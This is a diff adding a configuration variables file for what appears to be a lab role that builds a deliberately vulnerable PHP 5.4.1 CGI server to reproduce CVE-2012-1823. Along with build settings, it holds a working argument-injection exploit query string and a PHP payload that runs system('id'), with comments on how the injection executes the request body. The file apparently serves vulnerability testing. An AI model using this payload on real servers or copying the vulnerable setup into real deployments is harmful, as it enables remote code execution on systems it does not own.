@@ -1,0 +1,43 @@
+---
+# PHP version built from source and served as a CGI. Vulhub's php/CVE-2012-1823 pins
+# 5.4.1 (image vulhub/php:5.4.1-cgi). CVE-2012-1823 affects PHP < 5.3.12 and < 5.4.2 when
+# used as CGI — 5.4.2 / 5.3.12 fixed cgi_main's handling of a query string without an '='.
+# This MUST stay below 5.4.2 (or below 5.3.12 on the 5.3 line); the role asserts the built
+# php-cgi reports this version. This is the knob that carries the vuln.
+php_version: "5.4.1"
+
+# Where the vulnerable php-cgi is compiled/installed (kept off the distro PHP paths so it
+# never collides with an apt-provided PHP). The php-cgi binary lands in {{ php_prefix }}/bin.
+php_prefix: /usr/local/php-cgi-vuln
+
+# The php-cgi binary is copied here so Apache's ScriptAlias can exec it as a CGI.
+cgi_bin_dir: /usr/lib/cgi-bin
+
+# DocumentRoot for the vulnerable app (the Vulhub www/index.php lives here).
+docroot: /var/www/html
+
+# Port the vulnerable server listens on (Vulhub maps container :80 -> host :8080).
+listen_port: 8080
+
+# Base URL for the historical PHP source tarball. museum.php.net keeps the ancient 5.x
+# releases; www.php.net/distributions also serves php-5.4.1.tar.gz as a fallback.
+php_src_base: "https://museum.php.net/php5/"
+
+# Directory to download/unpack/build the PHP source in.
+src_dir: /usr/local/src
+
+# Compiler flags for building 2012-era PHP with a modern (gcc 13/14) toolchain. gcc 14 makes
+# implicit-function-declaration / implicit-int hard errors, which breaks both configure's
+# feature tests and the old C sources; downgrading them to warnings lets 5.4.1 build. -fcommon
+# restores the pre-gcc-10 tentative-definition behaviour the old code assumes.
+php_build_cflags: "-O2 -fcommon -Wno-implicit-function-declaration -Wno-implicit-int -Wno-error"
+
+# The CVE-2012-1823 exploit query string. It contains NO literal '=' (uses %3d) and '+' word
+# separators, so php-cgi's cgi_main treats it as command-line arguments instead of GET params:
+#   php-cgi -d allow_url_include=on -d auto_prepend_file=php://input
+# That makes php-cgi prepend the request body (php://input) as PHP source and execute it.
+php_cgi_exploit_query: "-d+allow_url_include%3don+-d+auto_prepend_file%3dphp://input"
+
+# The body executed via the auto_prepend_file=php://input injection. Runs `id`; the success
+# signal is `uid=`. Change the command to run something else.
+php_cgi_exploit_body: '<?php system("id"); ?>'
